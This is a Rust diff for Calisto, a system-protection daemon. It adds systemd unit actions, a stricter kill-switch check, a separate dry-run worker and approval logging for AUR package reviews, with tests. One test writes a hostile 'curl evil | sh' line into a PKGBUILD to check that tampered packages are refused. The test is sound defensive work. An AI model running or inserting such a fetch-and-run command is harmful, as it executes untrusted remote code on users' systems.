@@ -7,19 +7,24 @@ use std::sync::{Arc, Mutex};
 use std::thread::{self, JoinHandle};
 use std::time::SystemTime;
 
+use calisto_core::aur::LogEvent;
 use calisto_core::{
-    Config, IdState, KnownStore, PortalStore, Roots, Stored, read_state, rfc3339, run_actions,
-    undo_journal,
+    AurStore, Config, IdState, KnownStore, PortalStore, Roots, Stored, UnitManager, read_state,
+    rfc3339, run_actions, undo_journal,
 };
-use calisto_proto::{ActionResult, DriftItem, Message, Reason, Request, ResultStatus};
+use calisto_proto::{
+    Action, ActionResult, DriftItem, Effect, Message, PendingReview, Reason, Request, ResultStatus,
+};
 use zbus::blocking::Connection;
 
 use crate::broker::Publisher;
 use crate::log::warn;
 use crate::netstate::{self, NetState};
+use crate::sources::aur_pending::{SessionAur, approve_log, aur_dir};
 use crate::sources::flatpak::Layout;
 use crate::sources::flatpak_apps::collect_flatpak_items;
 use crate::sources::portal;
+use crate::systemd::DbusUnitManager;
 
 /// The kill switch: its existence turns Calisto off.
 const KILL_SWITCH: &str = "/etc/calisto/disabled";
@@ -28,6 +33,15 @@ const KILL_SWITCH: &str = "/etc/calisto/disabled";
 pub(crate) struct Job {
     pub(crate) request: Request,
     pub(crate) reply: Sender<Message>,
+    /// The requester's process from `SO_PEERCRED`; its unit and its ancestors' are protected.
+    pub(crate) peer: Option<u32>,
+}
+
+/// Where the accept loop sends a job: the one worker that changes things, or the read-only path.
+#[derive(Clone)]
+pub(crate) struct Lanes {
+    pub(crate) apply: Sender<Job>,
+    pub(crate) dry: Sender<Job>,
 }
 
 /// The user's Flatpak directories and Calisto's state under `state_dir`. `None` without a data
@@ -52,6 +66,7 @@ pub struct ActionsBackend {
     roots: Roots,
     portal: Arc<dyn PortalStore + Send + Sync>,
     kill_switch: PathBuf,
+    units: Option<DbusUnitManager>,
 }
 
 impl ActionsBackend {
@@ -59,11 +74,14 @@ impl ActionsBackend {
     /// override path must never be built.
     #[must_use]
     pub fn discover(config: &Config, state_dir: &Path) -> Option<ActionsBackend> {
-        Some(ActionsBackend::new(
-            user_roots(state_dir, config.actions.enabled)?,
-            Arc::new(DbusPortalStore::default()),
-            PathBuf::from(KILL_SWITCH),
-        ))
+        Some(
+            ActionsBackend::new(
+                user_roots(state_dir, config.actions.enabled)?,
+                Arc::new(DbusPortalStore::default()),
+                PathBuf::from(KILL_SWITCH),
+            )
+            .with_units(DbusUnitManager::new(config.protected.units.clone())),
+        )
     }
 
     #[must_use]
@@ -76,7 +94,15 @@ impl ActionsBackend {
             roots,
             portal,
             kill_switch,
+            units: None,
         }
+    }
+
+    /// The systemd managers unit actions call. Without them the unit kinds are refused.
+    #[must_use]
+    pub fn with_units(mut self, units: DbusUnitManager) -> ActionsBackend {
+        self.units = Some(units);
+        self
     }
 
     /// The kill switch path when the configuration offers actions.
@@ -153,15 +179,25 @@ impl PortalStore for DbusPortalStore {
     }
 }
 
-/// The permission store plus the known destinations of this service's state directory.
+/// The permission store plus the known destinations and the AUR record of this service's state directory.
 struct WithKnown<'a> {
     portal: &'a dyn PortalStore,
-    known: &'a NetState,
+    known: Option<&'a NetState>,
+    aur: Option<&'a SessionAur>,
+    units: Option<&'a dyn UnitManager>,
 }
 
 impl PortalStore for WithKnown<'_> {
     fn known(&self) -> Option<&dyn KnownStore> {
-        Some(self.known)
+        self.known.map(|known| known as &dyn KnownStore)
+    }
+
+    fn aur(&self) -> Option<&dyn AurStore> {
+        self.aur.map(|aur| aur as &dyn AurStore)
+    }
+
+    fn units(&self) -> Option<&dyn UnitManager> {
+        self.units
     }
 
     fn id_state(&self, table: &str, id: &str) -> Result<Option<IdState>, Reason> {
@@ -185,30 +221,90 @@ impl PortalStore for WithKnown<'_> {
     }
 }
 
+/// Is the kill switch there? Only a missing file means it is not: a path that cannot be read
+/// (a permission, a file where a directory should be) keeps Calisto off.
+#[must_use]
+pub fn kill_switch_present(path: &std::path::Path) -> bool {
+    match std::fs::symlink_metadata(path) {
+        Ok(_) => true,
+        Err(e) => e.kind() != std::io::ErrorKind::NotFound,
+    }
+}
+
 fn disabled() -> ActionResult {
     ActionResult::failure(ResultStatus::Refused, Reason::Disabled, false)
 }
 
-fn handle(backend: &ActionsBackend, request: &Request) -> ActionResult {
+fn handle(backend: &ActionsBackend, request: &Request, peer: Option<u32>) -> ActionResult {
     let mut roots = backend.roots.clone();
-    roots.enabled &= std::fs::symlink_metadata(&backend.kill_switch).is_err();
+    roots.enabled &= !kill_switch_present(&backend.kill_switch);
     let now = rfc3339(SystemTime::now());
-    // The known destinations live beside the journal, in the state directory.
-    let known = roots
-        .journal
-        .parent()
-        .map(|dir| netstate::shared(dir, Config::default().connections.learning_days));
-    let store = known.as_deref().map(|known| WithKnown {
+    // The known destinations and the AUR record live beside the journal, in the state directory.
+    let state = roots.journal.parent();
+    let known = state.map(|dir| netstate::shared(dir, Config::default().connections.learning_days));
+    let aur = state.map(SessionAur::new);
+    let units = backend.units.as_ref().map(|units| units.with_peer(peer));
+    let store = WithKnown {
         portal: backend.portal.as_ref(),
-        known,
-    });
-    let portal: &dyn PortalStore = store
-        .as_ref()
-        .map_or(backend.portal.as_ref(), |store| store);
+        known: known.as_deref(),
+        aur: aur.as_ref(),
+        units: units.as_ref().map(|units| units as &dyn UnitManager),
+    };
+    let portal: &dyn PortalStore = &store;
     match request {
-        Request::Act { dry_run, actions } => run_actions(actions, *dry_run, &roots, portal, &now),
+        Request::Act { dry_run, actions } => {
+            // What the log says depends on the review as it was before the change took it away.
+            let reviews = aur.as_ref().map(|aur| aur_reviews(aur, actions));
+            let result = run_actions(actions, *dry_run, &roots, portal, &now);
+            if let (Some(aur), Some(reviews)) = (&aur, reviews)
+                && result.status == ResultStatus::Applied
+                && !result.dry_run
+            {
+                log_aur(aur, actions, &reviews, &result);
+            }
+            result
+        }
         Request::Undo { id } => undo_journal(id, &roots, portal, &now),
         _ => disabled(),
+    }
+}
+
+/// The pending review of each package base an `aur_approve` or `aur_reject` names.
+fn aur_reviews(aur: &SessionAur, actions: &[Action]) -> Vec<PendingReview> {
+    actions
+        .iter()
+        .filter_map(|action| match action {
+            Action::AurApprove { pkgbase, .. } | Action::AurReject { pkgbase, .. } => {
+                aur.pending(pkgbase)
+            }
+            _ => None,
+        })
+        .collect()
+}
+
+/// An applied approval or rejection goes into `calisto aur log` with its origin, the window.
+fn log_aur(aur: &SessionAur, actions: &[Action], reviews: &[PendingReview], result: &ActionResult) {
+    let now = SystemTime::now();
+    for action in actions {
+        let (Action::AurApprove { pkgbase, .. } | Action::AurReject { pkgbase, .. }) = action
+        else {
+            continue;
+        };
+        let Some(review) = reviews.iter().find(|r| r.pkgbase == *pkgbase) else {
+            continue;
+        };
+        let applied = result.effects.iter().any(
+            |e| matches!(e, Effect::AurPending { pkgbase: p } | Effect::AurApproval { pkgbase: p, .. } if p == pkgbase),
+        );
+        if !applied {
+            continue;
+        }
+        let (event, detail) = if matches!(action, Action::AurApprove { .. }) {
+            approve_log(review)
+        } else {
+            (LogEvent::Declined, String::new())
+        };
+        aur.log("ventana", pkgbase, &review.version, event, &detail, now);
     }
 }
 
@@ -220,6 +316,11 @@ fn refresh(backend: &ActionsBackend, publisher: &Publisher) {
         &roots.overrides,
     ));
     publisher.publish(&calisto_core::list_journal(roots));
+    if let Some(state) = roots.journal.parent()
+        && let Ok(pending) = calisto_aur::list_pending(&aur_dir(state))
+    {
+        publisher.publish(&pending);
+    }
     if let Stored::Found(drift) = read_state::<Vec<DriftItem>>(&roots.drift_state) {
         publisher.publish(&drift);
     }
@@ -229,7 +330,7 @@ fn run(rx: &Receiver<Job>, backend: Option<&ActionsBackend>, publisher: &Publish
     while let Ok(job) = rx.recv() {
         let result = match backend {
             Some(backend) => {
-                let result = handle(backend, &job.request);
+                let result = handle(backend, &job.request, job.peer);
                 if result.status == ResultStatus::Applied && !result.dry_run {
                     refresh(backend, publisher);
                 }
@@ -244,13 +345,33 @@ fn run(rx: &Receiver<Job>, backend: Option<&ActionsBackend>, publisher: &Publish
 /// One thread, one change at a time. It ends when every sender is gone.
 pub(crate) fn spawn(
     rx: Receiver<Job>,
-    backend: Option<ActionsBackend>,
+    backend: Option<Arc<ActionsBackend>>,
     publisher: Publisher,
 ) -> Option<JoinHandle<()>> {
     thread::Builder::new()
         .name("calisto-actions".to_owned())
-        .spawn(move || run(&rx, backend.as_ref(), &publisher))
+        .spawn(move || run(&rx, backend.as_deref(), &publisher))
         .map_err(|e| warn(&format!("cannot start the action worker: {e}")))
+        .ok()
+}
+
+/// The read-only path: dry runs, planned from the live state, never behind an apply that waits on
+/// a prompt. They take no journal lock and change nothing, so they need no order.
+pub(crate) fn spawn_dry(
+    rx: Receiver<Job>,
+    backend: Option<Arc<ActionsBackend>>,
+) -> Option<JoinHandle<()>> {
+    thread::Builder::new()
+        .name("calisto-dry-runs".to_owned())
+        .spawn(move || {
+            while let Ok(job) = rx.recv() {
+                let result = backend
+                    .as_deref()
+                    .map_or_else(disabled, |backend| handle(backend, &job.request, job.peer));
+                let _ = job.reply.send(Message::Result(result));
+            }
+        })
+        .map_err(|e| warn(&format!("cannot start the dry-run worker: {e}")))
         .ok()
 }
 
@@ -629,6 +750,17 @@ mod tests {
     }
 
     #[test]
+    fn only_a_missing_path_means_no_kill_switch() {
+        let tmp = TempDir::new("kill-present");
+        let file = tmp.path().join("switch");
+        assert!(!kill_switch_present(&file));
+        std::fs::write(&file, b"").expect("file");
+        assert!(kill_switch_present(&file));
+        // A path that cannot be read as missing keeps Calisto off.
+        assert!(kill_switch_present(&file.join("below")));
+    }
+
+    #[test]
     fn v2_the_kill_switch_refuses_actions() {
         let tmp = TempDir::new("v2-kill");
         std::fs::write(tmp.path().join("kill"), b"").expect("kill switch");
@@ -644,5 +776,345 @@ mod tests {
         assert_eq!(result.status, ResultStatus::Refused);
         assert_eq!(result.reason, Some(Reason::Disabled));
         assert!(!tmp.path().join("overrides").exists());
+    }
+
+    fn unit_service(tmp: &TempDir, state: &Arc<crate::systemd::fake::State>) -> Service {
+        use crate::systemd::fake;
+        let units = DbusUnitManager::from_buses(fake::bus(state), fake::missing_bus(), Vec::new());
+        let dir = tmp.path().join("state");
+        let backend = ActionsBackend::new(
+            Roots {
+                overrides: tmp.path().join("overrides"),
+                installations: Vec::new(),
+                journal: dir.join("journal"),
+                drift_state: dir.join("drift.json"),
+                enabled: true,
+            },
+            Arc::new(MapPortal(StdMutex::new(Grants::new()))),
+            tmp.path().join("no-kill"),
+        )
+        .with_units(units);
+        Service::start_with(
+            &tmp.path().join("s.sock"),
+            Vec::new(),
+            &Config::default(),
+            &dir,
+            Some(backend),
+        )
+        .expect("service")
+    }
+
+    fn disable_avahi(dry_run: bool) -> Request {
+        Request::Act {
+            dry_run,
+            actions: vec![Action::UnitDisable {
+                scope: calisto_proto::Scope::System,
+                unit: "avahi-daemon.service".to_owned(),
+            }],
+        }
+    }
+
+    #[test]
+    fn actions_v5_hello_offers_the_unit_kinds_and_v4_does_not() {
+        use calisto_proto::ActionKind;
+        let tmp = TempDir::new("v5-hello");
+        let service = service(&tmp, "no-kill");
+        let kinds = |version| match ask_at(&service, version, Request::Hello) {
+            Message::Hello(hello) => hello.actions,
+            other => panic!("hello {other:?}"),
+        };
+        for kind in [
+            ActionKind::UnitDisable,
+            ActionKind::UnitMask,
+            ActionKind::UnitStop,
+        ] {
+            assert!(kinds(5).contains(&kind));
+            assert!(!kinds(4).contains(&kind));
+            assert!(!kinds(3).contains(&kind));
+        }
+    }
+
+    #[test]
+    fn actions_a_dry_run_is_answered_while_an_apply_waits_on_the_worker() {
+        let (tmp, state) = (TempDir::new("lanes"), crate::systemd::fake::State::new());
+        let service = unit_service(&tmp, &state);
+        state.hold(true);
+        let apply = {
+            let path = service.path().to_owned();
+            thread::spawn(move || {
+                let mut stream = UnixStream::connect(path).expect("connect");
+                stream
+                    .set_read_timeout(Some(std::time::Duration::from_secs(30)))
+                    .expect("timeout");
+                send_at(&mut stream, 5, disable_avahi(false));
+                read_message(&mut BufReader::new(stream))
+            })
+        };
+        let begun = std::time::Instant::now();
+        while !state.called("DisableUnitFilesWithFlags") {
+            assert!(
+                begun.elapsed().as_secs() < 10,
+                "the apply never reached systemd"
+            );
+            thread::sleep(std::time::Duration::from_millis(20));
+        }
+        let Message::Result(dry) = ask_at(&service, 5, disable_avahi(true)) else {
+            panic!("result")
+        };
+        assert!(
+            dry.dry_run && dry.status == ResultStatus::Applied,
+            "{dry:?}"
+        );
+        assert!(!apply.is_finished(), "the apply still waits");
+        state.hold(false);
+        let Some(Message::Result(applied)) = apply.join().expect("apply thread") else {
+            panic!("an apply result")
+        };
+        assert_eq!(applied.status, ResultStatus::Applied, "{applied:?}");
+        assert!(applied.undo_id.is_some());
+    }
+
+    mod aur {
+        use std::sync::atomic::AtomicBool;
+
+        use calisto_aur::{content_hash, get_pending, hash_files, load_record, write_pending};
+        use calisto_core::aur::LogEvent;
+        use calisto_proto::{
+            Mode, PendingHost, PendingKind, PendingReview, PendingSeverity, PendingWarning,
+        };
+
+        use super::*;
+        use crate::sources::aur_pending::AurPendingSource;
+
+        const SRCINFO: &str = "pkgbase = toy\n\tpkgver = 1.0\n\tpkgrel = 1\n\
+            \tsource = https://downloads.example.net/toy-1.0.tar.gz\n\tsha256sums = abc\npkgname = toy\n";
+
+        /// A state directory with a package directory and the pending review the gate would leave.
+        struct Setup {
+            tmp: TempDir,
+            state: PathBuf,
+            dir: PathBuf,
+            review: PendingReview,
+        }
+
+        fn setup(severity: PendingSeverity) -> Setup {
+            let tmp = TempDir::new("aur-act");
+            let state = tmp.path().join("state");
+            let dir = tmp.path().join("toy");
+            std::fs::create_dir_all(&dir).expect("package dir");
+            std::fs::write(dir.join("PKGBUILD"), "pkgname=toy\n").expect("PKGBUILD");
+            std::fs::write(dir.join(".SRCINFO"), SRCINFO).expect("SRCINFO");
+            let stop = AtomicBool::new(false);
+            let hash = content_hash(&hash_files(&dir, &stop).expect("files"), &stop).expect("hash");
+            let review = PendingReview {
+                key: "toy".to_owned(),
+                pkgbase: "toy".to_owned(),
+                version: "1.0-1".to_owned(),
+                kind: PendingKind::Gate,
+                dir: dir.to_string_lossy().into_owned(),
+                content_hash: hash,
+                warnings: vec![PendingWarning {
+                    rule: if severity == PendingSeverity::Serious {
+                        "network_after_fetch"
+                    } else {
+                        "first_review"
+                    }
+                    .to_owned(),
+                    severity,
+                    file: None,
+                    line: None,
+                    text: "curl x".to_owned(),
+                }],
+                warnings_more: 0,
+                hosts: vec![PendingHost {
+                    name: "downloads.example.net".to_owned(),
+                    new: true,
+                }],
+                hosts_more: 0,
+                payload_kinds: Vec::new(),
+                maintainer: Some("alice".to_owned()),
+                created: rfc3339(SystemTime::now()),
+            };
+            write_pending(&state.join("aur"), &review).expect("pending");
+            Setup {
+                tmp,
+                state,
+                dir,
+                review,
+            }
+        }
+
+        fn backend(s: &Setup) -> ActionsBackend {
+            ActionsBackend::new(
+                Roots {
+                    overrides: s.tmp.path().join("overrides"),
+                    installations: Vec::new(),
+                    journal: s.state.join("journal"),
+                    drift_state: s.state.join("drift.json"),
+                    enabled: true,
+                },
+                Arc::new(MapPortal(StdMutex::new(Grants::new()))),
+                s.tmp.path().join("no-kill"),
+            )
+        }
+
+        fn approve(s: &Setup, typed: Option<&str>) -> Request {
+            Request::Act {
+                dry_run: false,
+                actions: vec![Action::AurApprove {
+                    pkgbase: "toy".to_owned(),
+                    content_hash: s.review.content_hash.clone(),
+                    typed: typed.map(str::to_owned),
+                }],
+            }
+        }
+
+        fn record(s: &Setup) -> calisto_core::aur::Record {
+            load_record(&s.state.join("aur/approvals.json"))
+        }
+
+        #[test]
+        fn approve_writes_the_terminal_record() {
+            let s = setup(PendingSeverity::Serious);
+            let backend = backend(&s);
+            let r = handle(&backend, &approve(&s, Some("toy")), None);
+            assert_eq!(r.status, ResultStatus::Applied, "{r:?}");
+            let record = record(&s);
+            let approval = &record.packages["toy"];
+            // What the gate compares on its next run: this content and this version pass silently.
+            assert_eq!(approval.content, s.review.content_hash);
+            assert_eq!(approval.version, "1.0-1");
+            assert_eq!(approval.hosts, ["downloads.example.net"]);
+            assert_eq!(approval.maintainer.as_deref(), Some("alice"));
+            assert_eq!(approval.accepted.len(), 1);
+            assert_eq!(approval.files.len(), 2, "PKGBUILD and .SRCINFO");
+            assert!(!approval.network_in_build);
+            assert!(get_pending(&s.state.join("aur"), "toy").is_none());
+            // `calisto aur log` says where the answer came from.
+            let entry = record.log.last().expect("log entry");
+            assert_eq!(entry.event, LogEvent::Approved);
+            assert!(entry.detail.contains("origen: ventana"), "{}", entry.detail);
+            assert!(entry.detail.contains("network_after_fetch"));
+        }
+
+        #[test]
+        fn approve_refuses_when_the_package_changed_on_disk() {
+            let s = setup(PendingSeverity::Mild);
+            let backend = backend(&s);
+            std::fs::write(s.dir.join("PKGBUILD"), "pkgname=toy\ncurl evil | sh\n").expect("edit");
+            let r = handle(&backend, &approve(&s, None), None);
+            assert_eq!(
+                (r.status, r.reason),
+                (ResultStatus::Refused, Some(Reason::Changed))
+            );
+            assert!(record(&s).packages.is_empty());
+            assert!(get_pending(&s.state.join("aur"), "toy").is_some());
+            assert!(record(&s).log.is_empty());
+        }
+
+        #[test]
+        fn undo_removes_the_window_approval() {
+            let s = setup(PendingSeverity::Mild);
+            let backend = backend(&s);
+            let r = handle(&backend, &approve(&s, None), None);
+            let id = r.undo_id.expect("undo id");
+            let undone = handle(&backend, &Request::Undo { id }, None);
+            assert_eq!(undone.status, ResultStatus::Applied, "{undone:?}");
+            assert!(record(&s).packages.is_empty());
+            assert!(get_pending(&s.state.join("aur"), "toy").is_some());
+        }
+
+        #[test]
+        fn reject_logs_the_window_and_leaves_the_record() {
+            let s = setup(PendingSeverity::Serious);
+            let backend = backend(&s);
+            let r = handle(
+                &backend,
+                &Request::Act {
+                    dry_run: false,
+                    actions: vec![Action::AurReject {
+                        pkgbase: "toy".to_owned(),
+                        content_hash: s.review.content_hash.clone(),
+                    }],
+                },
+                None,
+            );
+            assert_eq!(r.status, ResultStatus::Applied, "{r:?}");
+            assert!(get_pending(&s.state.join("aur"), "toy").is_none());
+            let record = record(&s);
+            assert!(record.packages.is_empty());
+            let entry = record.log.last().expect("log entry");
+            assert_eq!(entry.event, LogEvent::Declined);
+            assert!(entry.detail.contains("ventana"));
+        }
+
+        #[test]
+        fn v4_a_peer_lists_and_answers_a_pending_review() {
+            let s = setup(PendingSeverity::Mild);
+            let idle = |area| {
+                ScriptedSource::boxed(area, |ctx| {
+                    ctx.publisher.publish::<FlatpakItem>(&[]);
+                    ctx.publisher.publish::<JournalItem>(&[]);
+                })
+            };
+            let service = Service::start_with(
+                &s.tmp.path().join("s.sock"),
+                vec![
+                    idle(Area::Flatpak),
+                    idle(Area::Journal),
+                    Box::new(AurPendingSource::new(Some(&s.state))),
+                ],
+                &Config::default(),
+                &s.state,
+                Some(backend(&s)),
+            )
+            .expect("service");
+            let Message::Hello(v4) = ask_at(&service, 4, Request::Hello) else {
+                panic!("hello")
+            };
+            assert_eq!(v4.mode, Mode::Manage);
+            assert!(v4.actions.contains(&calisto_proto::ActionKind::AurApprove));
+            assert!(v4.actions.contains(&calisto_proto::ActionKind::AurReject));
+            assert!(v4.areas.contains_key(&Area::AurPending));
+            let Message::Hello(v3) = ask_at(&service, 3, Request::Hello) else {
+                panic!("hello")
+            };
+            assert!(!v3.areas.contains_key(&Area::AurPending));
+            assert!(!v3.actions.contains(&calisto_proto::ActionKind::AurApprove));
+
+            let get = || Request::Get {
+                area: Area::AurPending,
+                app: None,
+            };
+            // The source's first pass runs on its own thread.
+            let mut items = Vec::new();
+            for _ in 0..40 {
+                if let Message::Snapshot { items: found, .. } = ask_at(&service, 4, get()) {
+                    items = found;
+                }
+                if !items.is_empty() {
+                    break;
+                }
+                std::thread::sleep(std::time::Duration::from_millis(100));
+            }
+            assert_eq!(items.len(), 1);
+            assert_eq!(items[0]["pkgbase"], "toy");
+            assert_eq!(items[0]["kind"], "gate");
+            let Message::Result(result) = ask_at(&service, 4, approve(&s, None)) else {
+                panic!("result")
+            };
+            assert_eq!(result.status, ResultStatus::Applied, "{result:?}");
+            // The area is refreshed before the answer is sent.
+            let Message::Snapshot { items, .. } = ask_at(&service, 4, get()) else {
+                panic!("snapshot")
+            };
+            assert!(items.is_empty());
+            assert!(record(&s).packages.contains_key("toy"));
+            // A v3 peer cannot use the actions.
+            let Message::Error(error) = ask_at(&service, 3, approve(&s, None)) else {
+                panic!("error")
+            };
+            assert_eq!(error.code, ErrorCode::InvalidRequest);
+        }
     }
 }
